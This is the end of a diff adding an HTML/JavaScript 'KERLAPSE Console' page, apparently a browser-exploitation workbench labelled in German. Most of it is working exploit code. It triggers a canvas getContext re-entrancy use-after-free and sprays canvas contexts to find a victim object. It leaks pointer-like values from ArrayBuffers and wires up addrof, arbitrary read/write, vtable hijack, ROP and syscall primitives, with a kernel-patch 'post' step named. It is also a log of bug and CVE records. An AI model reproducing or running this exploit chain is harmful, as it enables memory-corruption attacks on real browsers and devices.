+      tr.innerHTML = "<td><code>" + escHtml(k) + "</code></td><td>" + (v === true ? "ja" : v === false ? "nein" : escHtml(String(v))) + "</td><td>" + escHtml(typeof v === "object" ? JSON.stringify(v) : String(v)) + "</td>";
+      tbody.appendChild(tr);
+    }
+  }
+
+  function labFeatures() {
+    var d = {};
+    var apis = ["WebAssembly", "SharedArrayBuffer", "OffscreenCanvas", "ImageDecoder", "VideoFrame", "FontFace", "ReadableStream", "structuredClone", "WeakRef", "FinalizationRegistry", "WebGLRenderingContext", "WebGL2RenderingContext", "Atomics"];
+    for (var i = 0; i < apis.length; i++) { try { d[apis[i]] = (typeof window[apis[i]] !== "undefined"); } catch (e) { d[apis[i]] = "ex"; } }
+    d.crossOriginIsolated = !!window.crossOriginIsolated;
+    d.deviceMemory = navigator.deviceMemory || null;
+    d.performance_memory = !!performance.memory;
+    d.userAgent = navigator.userAgent.slice(0, 120);
+    renderLabFeatures(d);
+    labLog("API-Inventar: " + Object.keys(d).length + " Felder");
+    labSave({ test: "features", data: d, ts: Date.now() });
+    return d;
+  }
+
+  function labMemory() {
+    var m = null;
+    try { if (performance.memory) m = { used: performance.memory.usedJSHeapSize, total: performance.memory.totalJSHeapSize, limit: performance.memory.jsHeapSizeLimit }; } catch (e) {}
+    labLog("Speicher: " + JSON.stringify(m));
+    labSave({ test: "memory", data: m, ts: Date.now() });
+    return m;
+  }
+
+  function labGC() {
+    if (typeof FinalizationRegistry === "undefined") { labLog("GC: FinalizationRegistry nicht verfügbar"); return; }
+    var fired = false;
+    var reg = new FinalizationRegistry(function () { fired = true; });
+    var target = { data: new Array(1024).fill(0) };
+    reg.register(target, "gc");
+    target = null;
+    try { for (var i = 0; i < 5; i++) new Array(10000).fill(i); } catch (e) {}
+    setTimeout(function () {
+      labLog("GC-Probe: fired=" + fired);
+      labSave({ test: "gc", data: { fired: fired }, ts: Date.now() });
+    }, 500);
+  }
+
+  function labRepro() {
+    var runs = [];
+    for (var run = 1; run <= 5; run++) {
+      var entry = { run: run, alphaFired: 0, innerExists: false, outerExists: false, sameWrapper: null, error: null };
+      try {
+        var c = document.createElement("canvas"); c.width = 1; c.height = 1;
+        var inner = null, alphaFired = 0;
+        var opts = { get alpha() { alphaFired++; if (alphaFired === 1) inner = c.getContext("2d"); return false; } };
+        var outer = null; try { outer = c.getContext("bitmaprenderer", opts); } catch (e) { entry.error = e.message; }
+        entry.alphaFired = alphaFired;
+        entry.innerExists = !!inner;
+        entry.outerExists = !!outer;
+        entry.sameWrapper = (outer === inner);
+      } catch (e) { entry.error = e.message; }
+      runs.push(entry);
+    }
+    labLog("UAF ×5: " + JSON.stringify(runs.map(function (r) { return r.alphaFired + "/" + (r.innerExists ? "I" : "-"); })));
+    labSave({ test: "uaf_repro", data: runs, ts: Date.now() });
+    return runs;
+  }
+
+  function labReport() {
+    var report = {
+      timestamp: new Date().toISOString(),
+      session: state.sessionId,
+      ua: navigator.userAgent,
+      api: labFeatures(),
+      memory: labMemory(),
+      gc: labHistory().filter(function (x) { return x.test === "gc"; }).slice(-1)[0] || null,
+      uaf_repro: labHistory().filter(function (x) { return x.test === "uaf_repro"; }).slice(-1)[0] || null,
+      cve_bugs: bugs.slice(),
+      notes: ($("lab-note") && $("lab-note").value) || ""
+    };
+    var blob = new Blob([JSON.stringify(report, null, 2)], { type: "application/json" });
+    var url = URL.createObjectURL(blob);
+    var a = document.createElement("a");
+    a.href = url; a.download = "kerlapse_lab_" + Date.now() + ".json";
+    document.body.appendChild(a); a.click();
+    setTimeout(function () { document.body.removeChild(a); URL.revokeObjectURL(url); }, 100);
+    labLog("Bericht heruntergeladen");
+    return report;
+  }
+
+  function labNote() {
+    var cls = $("lab-class") ? $("lab-class").value : "note";
+    var note = $("lab-note") ? $("lab-note").value : "";
+    labSave({ test: "note", data: { class: cls, note: note }, ts: Date.now() });
+    labLog("Notiz gespeichert: [" + cls + "] " + note);
+    if ($("lab-note")) $("lab-note").value = "";
+  }
+
+  // ==== Boot ====
+  function boot() {
+    if (booted) return;
+    booted = true;
+    initSessionId();
+    initVictimAlias();
+    loadBugs();
+    renderBugs();
+    refreshScanSelect();
+    refreshScanResults();
+    renderLabHistory();
+    setInterval(function () {
+      var el = $("meta-uptime"); if (el) el.textContent = Math.floor((Date.now() - bootedAt) / 1000) + "s";
+    }, 1000);
+    var uaEl = $("bug-ua-live"); if (uaEl) uaEl.textContent = (navigator.userAgent || "").slice(0, 40);
+
+    // Event-Listener
+    document.querySelectorAll("[data-run-stage]").forEach(function (b) { b.addEventListener("click", function () { runStage(Number(b.getAttribute("data-run-stage")), false); }); });
+    document.querySelectorAll("[data-auto-stage]").forEach(function (b) { b.addEventListener("click", function () { runStage(Number(b.getAttribute("data-auto-stage")), true); }); });
+    document.querySelectorAll("[data-tail]").forEach(function (b) { b.addEventListener("click", function () { showTail(b.getAttribute("data-tail")); }); });
+    document.querySelectorAll("[data-drawer]").forEach(function (b) { b.addEventListener("click", function () { openDrawer(b.getAttribute("data-drawer")); }); });
+
+    var ids = {
+      "btn-poll-toggle": function () { setPolling(!pollTimer, true); },
+      "btn-poll-once": function () { pollOnce(true); },
+      "btn-run-m5-top": function () { runM5Fixed(false, true); },
+      "btn-init-ctx": function () { initVictimAlias(); appendTerm("[*] Victim/Alias init", true); },
+      "btn-send-beacon": function () {
+        var url = ($("beacon-url") && $("beacon-url").value) || "/send_result";
+        var payload = ($("beacon-payload") && $("beacon-payload").value) || "[BEACON-PING]";
+        try { navigator.sendBeacon(url, payload); appendTerm("[BEACON] sent: " + payload, true); } catch (e) {}
+      },
+      "btn-old-uaf": function () { var r = triggerBitmapUaf("D"); appendTerm("[OLD-UAF] " + JSON.stringify(r), true); },
+      "btn-old-spray": function () { var n = doSpray(parseInt($("legacy-count").value, 10) || 50, $("legacy-class").value, true); },
+      "btn-old-probe": function () { var r = runM5Fixed(false, true); },
+      "btn-oob-scan": function () { appendTerm("[OOB-SCAN] siehe stateStackLeak", true); },
+      "btn-auto-same": function () { runChain("SAFE"); },
+      "btn-auto-selected": function () { runStage(2, true); },
+      "btn-auto-usv": function () { runChain("USV"); },
+      "btn-reset-reload": function () { location.reload(); },
+      "btn-reset-soft": function () { resetAllStages(); },
+      "btn-safe-chain": function () { runChain("SAFE"); },
+      "btn-verify-only": function () { runChain("VERIFY"); },
+      "btn-pilot-usv": function () { runChain("USV"); },
+      "btn-agg-chain": function () { runChain("AGG"); },
+      "btn-reset-all": function () { resetAllStages(); },
+      "btn-emergency-reload": function () { location.reload(); },
+      "btn-arsenal-log": function () { ExploitPrimitives.validateGadgets(); },
+      "btn-rop-preview": function () { ExploitPrimitives.showDependencyChain(); },
+      "btn-post-info": function () { appendTerm("[POST] ucred_patch_root_kstuff_fpkg_info_only", true); },
+      "btn-ar-all": function () { AddrofProbe.runAndLog(); },
+      "btn-ar-diag": function () { AddrofProbe.logDiagnostics(); },
+      "btn-ar-clear": function () { AddrofProbe._lines = []; var el = $("ar-term"); if (el) el.textContent = ""; },
+      "btn-ar-s1": function () { AddrofProbe.runOne("marker_propagation"); },
+      "btn-ar-s2": function () { AddrofProbe.runOne("typed_array_length"); },
+      "btn-ar-s3": function () { AddrofProbe.runOne("reentrancy_leak"); },
+      "btn-ar-s4": function () { AddrofProbe.runOne("ab_pointer_scan"); },
+      "btn-ar-s5": function () { AddrofProbe.runOne("state_stack_leak"); },
+      "btn-prim-all": function () { ExploitPrimitives.runAndLog("checkAll"); },
+      "btn-prim-dep": function () { ExploitPrimitives.runAndLog("showDependencyChain"); },
+      "btn-prim-pat": function () { ExploitPrimitives.runAndLog("showAddrofPatterns"); },
+      "btn-prim-gad": function () { ExploitPrimitives.runAndLog("validateGadgets"); },
+      "btn-addrof-alias": function () { ExploitPrimitives.runAndLog("addrof", [window.alias]); },
+      "btn-addrof-victim": function () { ExploitPrimitives.runAndLog("addrof", [window.victim]); },
+      "btn-addrof-pre": function () { ExploitPrimitives.runAndLog("addrofPrecheck"); },
+      "btn-arb-read": function () { ExploitPrimitives.runAndLog("arbRead64", [0x12a7920]); },
+      "btn-arb-write": function () { ExploitPrimitives.runAndLog("arbWrite64", [0x12a7920, 0xdeadbeef]); },
+      "btn-arb-pre": function () { ExploitPrimitives.runAndLog("arbRWPrecheck"); },
+      "btn-vt": function () { ExploitPrimitives.runAndLog("vtableHijack", [window.victim, "0x0"]); },
+      "btn-vt-pre": function () { ExploitPrimitives.runAndLog("vtablePrecheck"); },
+      "btn-rop-pre": function () { ExploitPrimitives.runAndLog("ropPrecheck"); },
+      "btn-sys-pre": function () { ExploitPrimitives.runAndLog("syscallPrecheck"); },
+      "btn-m5-diag": function () { runM5Fixed(false, true); },
+      "btn-m5-16b": function () { runM5Fixed(true, true); },
+      "btn-bug-save": function () {
+        var id = $("bug-id").value.trim(); if (!id) { appendTerm("[BUG] Kein CVE-ID", true); return; }
+        window.Registry.bug_add(id, $("bug-comp").value.trim(), $("bug-desc").value.trim(), $("bug-fix").value.trim(), $("bug-poc").value.trim());
+        $("bug-id").value = ""; $("bug-comp").value = ""; $("bug-desc").value = ""; $("bug-fix").value = ""; $("bug-poc").value = "";
+        appendTerm("[BUG] " + id + " gespeichert", true);
+        refreshScanSelect();
+      },
+      "btn-bug-export": function () {
+        var blob = new Blob([JSON.stringify({ bugs: bugs }, null, 2)], { type: "application/json" });
+        var url = URL.createObjectURL(blob);
+        var a = document.createElement("a");
+        a.href = url; a.download = "kerlapse_bugs_" + Date.now() + ".json";
+        document.body.appendChild(a); a.click();
+        setTimeout(function () { document.body.removeChild(a); URL.revokeObjectURL(url); }, 100);
+        appendTerm("[BUG] Export erstellt", true);
+      },
+      "btn-bug-import": function () { $("bug-import-file").click(); },
+      "scan-refresh-list": function () { refreshScanSelect(); appendTerm("[SCAN] Liste aktualisiert", true); },
+      "scan-one-btn": function () { window.Registry.scan_selected(); },
+      "scan-all-btn": function () { window.Registry.scan_all(); },
+      "scan-stop-btn": function () { window.Registry.scan_stop(); },
+      "scan-clear-btn": function () { window.Registry.scan_clear(); appendTerm("[SCAN] Ergebnisse geleert", true); },
+      "btn-lab-features": function () { labFeatures(); },
+      "btn-lab-mem": function () { labMemory(); },
+      "btn-lab-gc": function () { labGC(); },
+      "btn-lab-repro": function () { labRepro(); },
+      "btn-lab-report": function () { labReport(); },
+      "btn-lab-clear": function () { localStorage.removeItem(LAB_KEY); renderLabHistory(); labLog("Verlauf geleert"); },
+      "btn-lab-note": function () { labNote(); },
+      "btn-cmd-focus": function () { $("cmd-input").focus(); },
+      "btn-cmd-run": function () {
+        var code = $("cmd-input").value;
+        if (!code.trim()) return;
+        appendTerm("[CMD] " + code, true);
+        runCode(code, true);
+        $("cmd-input").value = "";
+      }
+    };
+    Object.keys(ids).forEach(function (id) { var el = $(id); if (el) el.addEventListener("click", ids[id]); });
+
+    $("bug-import-file").addEventListener("change", function (e) {
+      var file = e.target.files[0]; if (!file) return;
+      var reader = new FileReader();
+      reader.onload = function (ev) {
+        try {
+          var parsed = JSON.parse(ev.target.result);
+          if (parsed && Array.isArray(parsed.bugs)) {
+            bugs = parsed.bugs.map(normalizeBug);
+            saveBugs(); renderBugs(); refreshScanSelect();
+            appendTerm("[BUG] Import: " + bugs.length + " CVEs", true);
+          }
+        } catch (err) { appendTerm("[BUG] Import-Fehler: " + err.message, true); }
+      };
+      reader.readAsText(file);
+      e.target.value = "";
+    });
+
+    appendTerm("[*] KERLAPSE Console V8 initialisiert", true);
+    appendTerm("[*] Session: " + state.sessionId, true);
+    appendTerm("[*] Primitives: BLOCKED (siehe Sektion)", true);
+  }
+
+  if (document.readyState === "loading") document.addEventListener("DOMContentLoaded", boot);
+  else boot();
+})();
+</script>
+
+<script>
+/* KERLAPSE_FIX_OVERRIDE_V1 */
+(function () {
+  if (!window.Registry || !window.AddrofProbe || !window.ExploitPrimitives) {
+    console.warn("[OVERRIDE] beta3 not loaded");
+    return;
+  }
+  window.__victimIdx = -1;
+  window.__lastHits = [];
+  function isPointerLikeFixed(v) {
+    if (typeof v !== "number" || !isFinite(v) || v === 0) return false;
+    var buf = new ArrayBuffer(8);
+    new Float64Array(buf)[0] = v;
+    var u = new Uint32Array(buf);
+    var hi = u[1], lo = u[0];
+    if ((hi & 0x7ff00000) === 0) {
+      if ((hi & 0xfffff) === 0 && lo === 0) return false;
+      return true;
+    }
+    return false;
+  }
+  function f2hexFixed(f) {
+    var b = new ArrayBuffer(8);
+    new Float64Array(b)[0] = f;
+    var u = new Uint32Array(b);
+    return "0x" + u[1].toString(16).padStart(8, "0") + u[0].toString(16).padStart(8, "0");
+  }
+  window.__classifyDouble = function (v) {
+    var buf = new ArrayBuffer(8);
+    new Float64Array(buf)[0] = v;
+    var u = new Uint32Array(buf);
+    var hex = "0x" + u[1].toString(16).padStart(8, "0") + u[0].toString(16).padStart(8, "0");
+    return { hex: hex, subnormal: (u[1] & 0x7ff00000) === 0 && (u[1] !== 0 || u[0] !== 0), pointerLike: isPointerLikeFixed(v) };
+  };
+  window.Registry.trigger_uaf_real = function () {
+    var c = document.createElement("canvas");
+    c.width = 1; c.height = 1;
+    var inner = null, runs = 0;
+    var opts = {};
+    Object.defineProperty(opts, "desynchronized", {
+      configurable: true,
+      get: function () {
+        runs++;
+        if (runs === 1) inner = c.getContext("2d");
+        return false;
+      }
+    });
+    var outer = null;
+    try { outer = c.getContext("2d", opts); } catch (e) { outer = null; }
+    if (!inner || outer === inner) {
+      return { ok: false, runs: runs, inner: !!inner, diff: false };
+    }
+    window.alias = inner;
+    globalThis.alias = inner;
+    return { ok: true, runs: runs, inner: true, diff: true };
+  };
+  window.Registry.verify_spray_50 = function () {
+    var n = 100;
+    var list = [];
+    for (var i = 0; i < n; i++) {
+      var c = document.createElement("canvas");
+      c.width = 1; c.height = 1;
+      var ctx = c.getContext("2d");
+      ctx.setLineDash([i + 0.1, i + 0.2]);
+      list.push({ canvas: c, ctx: ctx, i: i });
+    }
+    window._verify_spray = list;
+    globalThis.spray = list;
+    return { sprayed: list.length };
+  };
+  window.__scanVictim = function () {
+    if (!window.alias) return { ok: false, err: "no alias" };
+    var list = window._verify_spray || [];
+    var hits = [];
+    try { window.alias.setLineDash([9.9, 8.8]); } catch (e) {}
+    for (var i = 0; i < list.length; i++) {
+      var d;
+      try { d = list[i].ctx.getLineDash(); } catch (e2) { continue; }
+      if (d.length === 2 && d[0] === 9.9 && d[1] === 8.8) hits.push(i);
+    }
+    window.__victimIdx = hits.length ? hits[0] : -1;
+    window.__lastHits = hits;
+    return { ok: hits.length > 0, hits: hits, victimIdx: window.__victimIdx };
+  };
+  window.Registry.victimIdx = function () {
+    return { victimIdx: window.__victimIdx, hits: window.__lastHits };
+  };
+  window.AddrofProbe._isPointerLike = isPointerLikeFixed;
+  window.AddrofProbe._f2hex = f2hexFixed;
+  window.Registry.isPointerLike = function (v) {
+    return { op: "isPointerLike", input: Number(v), result: isPointerLikeFixed(Number(v)) };
+  };
+  window.Registry.p2i = function (v) {
+    return { op: "p2i", input: Number(v), hex: f2hexFixed(Number(v)) };
+  };
+  window.Registry.stateStackLeak = function (saves) {
+    var n = Number(saves) || 8;
+    if (n > 400) n = 400;
+    if (!window.alias) return { ok: false, err: "no alias" };
+    for (var i = 0; i < n; i++) { try { window.alias.save(); } catch (e) { break; } }
+    var abs = [];
+    for (var sz = 1024; sz <= 8192; sz += 1024) {
+      for (var k = 0; k < 4; k++) { abs.push(new ArrayBuffer(sz)); }
+    }
+    var hits = [], total = 0;
+    for (var a = 0; a < abs.length; a++) {
+      var f = new Float64Array(abs[a]);
+      total += f.length;
+      for (var j = 0; j < f.length; j++) {
+        if (isPointerLikeFixed(f[j])) hits.push({ ab: a, index: j, hex: f2hexFixed(f[j]) });
+        if (hits.length >= 8) break;
+      }
+      if (hits.length >= 8) break;
+    }
+    for (var r = 0; r < n; r++) { try { window.alias.restore(); } catch (e2) { break; } }
+    return { ok: hits.length > 0, strategy: "state_stack_leak", saves: n, abs_allocated: abs.length, hits: hits, total: total };
+  };
+  console.log("[OVERRIDE] KERLAPSE_FIX_OVERRIDE_V1 applied");
+})();
+</script>
+
+</body>
+</html>
